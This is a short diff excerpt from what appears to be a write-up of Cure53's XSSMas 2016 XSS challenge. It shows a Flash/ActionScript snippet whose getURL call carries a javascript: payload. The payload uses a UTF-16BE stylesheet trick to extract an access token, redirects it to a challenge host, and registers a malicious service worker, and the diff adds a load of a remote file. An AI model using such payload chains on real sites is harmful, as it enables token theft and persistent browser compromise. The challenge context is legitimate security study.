@@ -108,6 +108,7 @@ _loc2_.onData = function(_loc2_)
 {
    getURL("javascript:`" + _loc2_ + "`<`e`?alert(`" + _loc2_.substr(0,37) + "`):plugin.innerHTML=`<link/charset=\'utf-16be\'rel=\'stylesheet\'href=\'//xssmas2016.cure53.de/token.json?v=`+`,*{animation:`.replace(/./g,`%2500$&`)+`\'onload=e()>`;e=e=>location=`//xssmas2016.cure53.de/pathway?access_token=`+escape(getComputedStyle(plugin).animation).replace(/%u(..)/g,`%$1%`).slice(54,93)+`&`.repeat(5493)+\"#<img/src/onerror=\'navigator.serviceWorker.register`token.jsonp\"+\'?v=\"});onfetch=e=>e.respondWith(fetch(\"//p0.al\"))//`.then(t=>location=t)\\\'>\'","");
 };
+_loc2_.load("//juicyfile.cure53.de");
 ```
 
 ### The second place by @cgvwzq 
